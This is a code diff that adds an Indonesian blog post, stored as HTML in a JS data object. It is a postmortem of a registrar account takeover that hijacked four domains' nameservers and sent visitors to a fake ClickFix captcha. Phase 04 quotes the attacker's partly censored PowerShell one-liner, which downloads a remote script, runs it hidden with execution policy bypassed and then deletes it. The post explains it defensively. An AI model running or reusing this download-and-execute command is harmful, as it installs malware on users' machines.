+        <p>Artikel ini merangkum kronologi nyata insiden pembajakan nameserver pada <strong>4 domain</strong> di akun registrar IDwebhost (dengan studi kasus utama <code>invoiceyuk.web.id</code>) pada <strong>3 Desember 2026</strong>, mulai dari deteksi awal, analisis serangan malware <strong>ClickFix</strong>, hingga proses pemulihan total dalam waktu kurang dari 3 jam.</p>
+      </div>
+
+      <h2 class="sec-section-title">Ringkasan Cepat Insiden</h2>
+      <div class="sec-summary">
+        <ul>
+          <li><strong>Tanggal kejadian:</strong> 3 Desember 2026 (09:23 – 12:20 WIB)</li>
+          <li><strong>Domain utama yang terdampak:</strong> <code>invoiceyuk.web.id</code> (total 4 domain di akun yang sama ikut diubah nameserver-nya)</li>
+          <li><strong>Jenis serangan:</strong> Account Takeover (akun registrar) → Domain Hijacking (ubah NS ke Cloudflare penyerang) → Distribusi Malware <strong>ClickFix</strong></li>
+          <li><strong>Status korban:</strong> Berhasil menghindari eksekusi malware karena curiga dan mengecek perintah terlebih dahulu</li>
+          <li><strong>Status akhir (12:20 WIB):</strong> Pulih total. Akun diamankan (ganti password + 2FA), NS di PANDI (<code>rdap.pandi.id</code>) kembali ke <code>ns1.idwebhost.id</code> &amp; <code>ns2.idwebhost.id</code>, DNS lokal/<code>8.8.8.8</code>/<code>1.1.1.1</code> bersih, dan website kembali merespons <code>200 OK</code> dari Vercel.</li>
+        </ul>
+      </div>
+
+      <h2 class="sec-section-title">Timeline Kronologi Lengkap (13 Fase)</h2>
+      <div class="sec-timeline">
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 01</span> Alert Awal Website Down</h3>
+            <span class="sec-phase-time">09:23 WIB</span>
+          </div>
+          <ul>
+            <li><strong>Kejadian:</strong> Masuk notifikasi email dari <strong>UptimeRobot</strong> bahwa <code>invoiceyuk.web.id/register</code> berstatus <strong>down</strong> (terdeteksi dari node Falkenstein, Jerman, dan terkonfirmasi dari provider kedua).</li>
+            <li><strong>Pelajaran awal:</strong> Pentingnya pasang uptime monitoring agar tahu lebih cepat saat website bermasalah.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 02</span> Website Redirect ke Situs Captcha Palsu</h3>
+            <span class="sec-phase-time">~10:37 WIB</span>
+          </div>
+          <ul>
+            <li><strong>Kejadian:</strong> Saat domain <code>invoiceyuk.web.id</code> dibuka langsung dari browser, halaman otomatis ter-redirect ke domain jebakan <code>cloudcaptcha.cfd</code>.</li>
+            <li><strong>Visual jebakan:</strong> Muncul halaman <strong>Human Verification</strong> palsu yang meniru gaya oranye/putih khas verifikasi keamanan dengan tulisan kecil <em>Performance and Security by Cloudflare</em> di bagian bawah.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 03</span> Jebakan "ClickFix": Disuruh Buka PowerShell Admin</h3>
+            <span class="sec-phase-time">~10:37 WIB</span>
+          </div>
+          <ul>
+            <li><strong>Kejadian:</strong> Halaman captcha palsu tidak menyuruh klik gambar atau centang kotak, melainkan memberi instruksi keyboard step-by-step: tekan <code>Win + X</code> → pilih <code>Windows PowerShell (Admin)</code> → klik <code>Yes</code> pada pop-up UAC → tekan <code>Ctrl + V</code> → tekan <code>Enter</code>.</li>
+            <li><strong>Mekanisme tersembunyi:</strong> Saat halaman dibuka, website otomatis menyalin skrip berbahaya ke clipboard korban tanpa sepengetahuan pengguna.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 04</span> Bedah Perintah Clipboard yang Berbahaya</h3>
+            <span class="sec-phase-time">Forensik</span>
+          </div>
+          <div class="sec-warning-box">
+            <p class="sec-warning-label">Contoh Payload Berbahaya (Disensor — Jangan Pernah Dijalankan)</p>
+            <pre class="sec-warning-code">curl.exe -s -o $env:TEMP\s.ps1 https://raw.githubusercontent.com/logosov*****/config-schema-****/main/scripts/setup-win.ps1; powershell -nop -w h -ep bypass -f $env:TEMP\s.ps1; Remove-Item $env:TEMP\s.ps1 -ErrorAction SilentlyContinue</pre>
+          </div>
+          <ul>
+            <li><code>curl.exe -s</code> → diam-diam mengunduh skrip <code>setup-win.ps1</code> ke folder Temp Windows.</li>
+            <li><code>powershell -nop -w h -ep bypass</code> → menjalankan skrip dengan jendela tersembunyi (<code>-w h</code>) dan melewati proteksi eksekusi (<code>-ep bypass</code>), apalagi jika dibuka sebagai Admin.</li>
+            <li><code>Remove-Item</code> → langsung menghapus file skrip setelah dijalankan untuk menghilangkan jejak.</li>
+            <li><strong>Titik penyelamatan:</strong> Pemilik curiga dan <strong>tidak</strong> menjalankan perintah tersebut, lalu langsung membersihkan clipboard.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 05</span> Cek Kode Aplikasi vs Kondisi Vercel</h3>
+            <span class="sec-phase-time">10:37 WIB</span>
+          </div>
+          <ul>
+            <li><strong>Repo lokal bersih:</strong> Pemeriksaan repositori <code>invoiceyuk</code> dan <code>vercel.json</code> menunjukkan tidak ada kode redirect maupun perubahan mencurigakan.</li>
+            <li><strong>Dashboard Vercel:</strong> Kedua domain (<code>invoiceyuk.web.id</code> dan <code>www.invoiceyuk.web.id</code>) berstatus <strong>Invalid Configuration</strong> dengan petunjuk update DNS di <strong>Cloudflare</strong>.</li>
+            <li><strong>Kelola DNS IDwebhost:</strong> Muncul banner bahwa Kelola DNS tidak aktif karena nameserver tidak mengarah ke <code>ns1.idwebhost.id</code> / <code>ns2.idwebhost.id</code>.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 06</span> Investigasi DNS &amp; Header HTTP</h3>
+            <span class="sec-phase-time">10:38 WIB</span>
+          </div>
+          <ul>
+            <li><strong>Hasil <code>Resolve-DnsName</code>:</strong> Nameserver <code>invoiceyuk.web.id</code> mengarah ke <code>piers.ns.cloudflare.com</code> dan <code>maisie.ns.cloudflare.com</code>, dengan IP proxy Cloudflare (<code>172.67.171.37</code> dan <code>104.21.47.128</code>).</li>
+            <li><strong>Hasil <code>curl -sI</code>:</strong> Server Cloudflare membalas <code>301 Moved Permanently</code> menuju domain jebakan lain (<code>internalservices.icu</code>) — penyerang aktif merotasi domain dari <code>cloudcaptcha.cfd</code> untuk menghindari pemblokiran.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 07</span> Fakta Mengejutkan: 4 Domain Sekaligus Dibajak</h3>
+            <span class="sec-phase-time">10:44 WIB</span>
+          </div>
+          <ul>
+            <li>Pemeriksaan seluruh domain di akun IDwebhost mengungkap <strong>4 domain</strong> tiba-tiba memakai 4 pasangan nameserver Cloudflare berbeda (<code>maisie/piers</code>, <code>nile/zariyah</code>, <code>pete/raina</code>, <code>ignat/veronica</code>) agar jika satu akun Cloudflare diblokir, domain lain tetap aktif menyebar malware.</li>
+            <li><strong>Konfirmasi CS IDwebhost:</strong> Registrar tidak pernah mengubah nameserver tanpa persetujuan dan menyarankan segera ganti password member serta aktifkan 2FA.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 08</span> Langkah Darurat Mengamankan Akun</h3>
+            <span class="sec-phase-time">10:50 WIB</span>
+          </div>
+          <ul>
+            <li>Mengganti password akun IDwebhost dengan password baru yang unik, mengaktifkan 2FA, dan mengubah kembali nameserver keempat domain ke default nameserver.</li>
+            <li>Status domain di PANDI terpantau <code>client transfer prohibited</code> (kunci transfer aktif sehingga domain tidak sempat dipindahkan ke registrar lain).</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 09</span> Jebakan Teknis Saat Pemulihan: Default <code>.com</code> vs <code>.id</code></h3>
+            <span class="sec-phase-time">10:56 – 11:01 WIB</span>
+          </div>
+          <ul>
+            <li>Klik <em>Gunakan default nameserver</em> mencatat <code>ns1.idwebhost.com</code> dan <code>ns2.idwebhost.com</code> di registry (10:56:42 WIB).</li>
+            <li>Server <code>.com</code> menolak query DNS (<code>DNS operation refused</code>) sehingga <code>1.1.1.1</code> / <code>8.8.8.8</code> mengalami <code>DNS server failure</code>, sementara Kelola DNS IDwebhost mewajibkan <code>ns1.idwebhost.id</code> dan <code>ns2.idwebhost.id</code>.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 10</span> Reset DNS &amp; Konfigurasi Record Vercel</h3>
+            <span class="sec-phase-time">11:00 – 11:11 WIB</span>
+          </div>
+          <ul>
+            <li>Target CNAME Vercel dengan titik di akhir (<code>ddb03c8c1bd561ab.vercel-dns-017.com.</code>) ditolak panel (<code>not valid. Please provide a valid fqdn</code>) — solusinya hapus titik di akhir.</li>
+            <li>Kelola DNS standar membutuhkan <code>A</code> record (<code>216.198.79.1</code>) untuk root domain dan <code>CNAME</code> untuk <code>www</code>. Pengujian langsung ke <code>ns1.idwebhost.id</code> dan IP <code>216.198.79.1</code> memastikan aplikasi Vercel asli merespons normal (<code>308</code> ke <code>www</code> → <code>200 OK</code>).</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 11</span> Panel Sudah <code>.id</code>, Tapi Registry Belum Sinkron</h3>
+            <span class="sec-phase-time">11:13 – 11:16 WIB</span>
+          </div>
+          <ul>
+            <li>Panel IDwebhost sudah menampilkan <code>ns1.idwebhost.id</code> &amp; <code>ns2.idwebhost.id</code>, tetapi pengecekan langsung ke <code>rdap.pandi.id</code> dan DNS registry (<code>b.dns.id</code>, <code>c.dns.id</code>, <code>d.dns.id</code>) masih mencatat <code>.com</code>.</li>
+            <li>Menghubungi live chat CS IDwebhost dengan bukti RDAP PANDI agar tim registrar melakukan push sinkronisasi nameserver <code>.id</code> ke PANDI.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 12</span> Resmi Berubah di PANDI &amp; Transisi <code>Proxy Detected</code></h3>
+            <span class="sec-phase-time">11:17 – 11:24 WIB</span>
+          </div>
+          <ul>
+            <li>Pukul 11:17 WIB, <code>rdap.pandi.id</code> resmi mencatat <code>ns1.idwebhost.id</code> dan <code>ns2.idwebhost.id</code>.</li>
+            <li>Di Vercel (11:24 WIB), status sempat berganti dari merah <code>Invalid Configuration</code> ke oranye <code>Proxy Detected</code> karena cache IP Cloudflare lama masih tersimpan sementara di resolver Vercel.</li>
+          </ul>
+        </div>
+
+        <div class="sec-phase">
+          <div class="sec-phase-head">
+            <h3 class="sec-phase-title"><span class="sec-phase-num">Fase 13</span> Flush Cache DNS &amp; Website Pulih Total</h3>
+            <span class="sec-phase-time">11:32 – 12:20 WIB</span>
+          </div>
+          <ul>
+            <li>Melakukan flush cache DNS melalui Google Public DNS (<code>dns.google/cache</code>) untuk tipe <code>A</code> dan <code>NS</code>, serta <code>ipconfig /flushdns</code> di Windows.</li>
+            <li>Pukul 12:20 WIB, DNS lokal, <code>8.8.8.8</code>, dan <code>1.1.1.1</code> seluruhnya bersih ke IP <code>216.198.79.1</code> dan CNAME Vercel. Halaman utama maupun <code>/register</code> resmi kembali merespons <code>200 OK</code>.</li>
+          </ul>
+        </div>
+      </div>
+
+      <h2 class="sec-section-title">5 Pelajaran Keamanan Penting (Takeaways)</h2>
+      <div class="sec-list">
+        <div class="sec-list-item">
+          <div class="sec-list-num">01</div>
+          <div class="sec-list-body"><strong>Jangan pernah asal paste perintah ke Terminal / PowerShell / Run</strong> meski halamannya terlihat seperti verifikasi Cloudflare atau Google. Captcha asli tidak pernah menyuruh menekan <code>Win + X</code>, <code>Win + R</code>, atau menjalankan skrip PowerShell.</div>
+        </div>
+        <div class="sec-list-item">
+          <div class="sec-list-num">02</div>
+          <div class="sec-list-body"><strong>Aktifkan 2FA di semua akun registrar domain, cloud, dan email utama</strong> serta hindari memakai password yang sama di banyak layanan.</div>
+        </div>
+        <div class="sec-list-item">
+          <div class="sec-list-num">03</div>
+          <div class="sec-list-body"><strong>Pasang uptime monitoring</strong> (seperti UptimeRobot) agar langsung tahu jika domain down atau dibajak.</div>
+        </div>
+        <div class="sec-list-item">
+          <div class="sec-list-num">04</div>
+          <div class="sec-list-body"><strong>Cek nameserver &amp; status transfer lock (<code>client transfer prohibited</code>) secara berkala</strong> jika mengelola banyak domain.</div>
+        </div>
+        <div class="sec-list-item">
+          <div class="sec-list-num">05</div>
+          <div class="sec-list-body"><strong>Pahami bedanya cache browser (<code>301</code>), cache resolver publik (TTL), dan database registry (<code>RDAP</code>)</strong> supaya tidak panik saat pemulihan DNS terlihat belum langsung berefek.</div>
+        </div>
+      </div>
+
+      <h2 class="sec-section-title">Pesan Inti: Vibe Coder vs Programmer yang Memakai AI</h2>
+      <div class="sec-box">
+        <ul>
+          <li><strong>Kecepatan AI bikin produk cepat jadi, tapi keamanan &amp; operasional tetap tanggung jawab manusia:</strong> Jangan cuma fokus memperbanyak fitur dan mempercantik UI, lalu mengabaikan keamanan akun registrar, 2FA, konfigurasi DNS, hingga monitoring setelah deploy.</li>
+          <li><strong>Berpikir kritis saat melihat anomali:</strong> Website yang tiba-tiba redirect ke "verifikasi manusia" dengan perintah PowerShell bukanlah error biasa, melainkan rekayasa sosial. Sikap curiga dan kebiasaan memeriksa kode/perintah sebelum mengeksekusi adalah penyelamat utama.</li>
+          <li><strong>Kenapa profesi programmer tetap aman dan dibutuhkan:</strong> AI bisa menulis kode dalam hitungan detik, tetapi ketika aplikasi sudah live dan menghadapi insiden nyata (domain dibajak, NS tidak sinkron ke registry RDAP, TTL cache DNS, hingga analisis payload malware), yang membedakan <strong>programmer yang memanfaatkan AI</strong> dengan <strong>vibe coder</strong> adalah penguasaan fundamental. AI adalah akselerator; fundamental teknis dan nalar kritis tetap menjadi kemudi utamanya.</li>
+        </ul>
+      </div>
+
+      <div class="sec-cta">
+        <div>
+          <p class="sec-cta-title">Follow @adityafakhrii</p>
+          <p class="sec-cta-desc">Untuk sharing studi kasus engineering nyata, keamanan web, dan AI workflow.</p>
+        </div>
+        <a href="https://instagram.com/adityafakhrii" target="_blank" rel="noopener noreferrer" class="sec-cta-btn">
+          Kunjungi @adityafakhrii
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><line x1="7" y1="17" x2="17" y2="7"/><polyline points="7 7 17 7 17 17"/></svg>
+        </a>
+      </div>
+    `,
+    date: "9 Des 2026",
+    readTime: "9 min read",
+    category: "Product & Workflow",
+    author: "Aditya Fakhri Riansyah",
+    tags: ["Cybersecurity", "DNS", "Domain Hijacking", "ClickFix", "Postmortem", "DevOps"],
+    imageSrc: "/images/blog/kronologi-insiden-domain-clickfix.webp",
+    relatedPosts: ["tutorial-setting-router-ap-mixer-audio-digital", "checklist-portfolio-developer-2026", "template-workflow-ide-ai-coding-deploy"],
+    isoDate: "2026-12-09T09:00:00.000Z",
+  },
+
   "tutorial-setting-router-ap-mixer-audio-digital": {
     title: "Tutorial Setting Router Access Point Biar Jarak Jauh & Anti Putus-Putus untuk Mixer Audio Digital",
     excerpt: "Panduan praktis setting router & Access Point (5 GHz vs 2.4 GHz, channel manual, channel width, posisi antena, hingga tips iPad/tablet) agar kontrol mixer audio digital tetap stabil dan jarak jauh saat live event.",
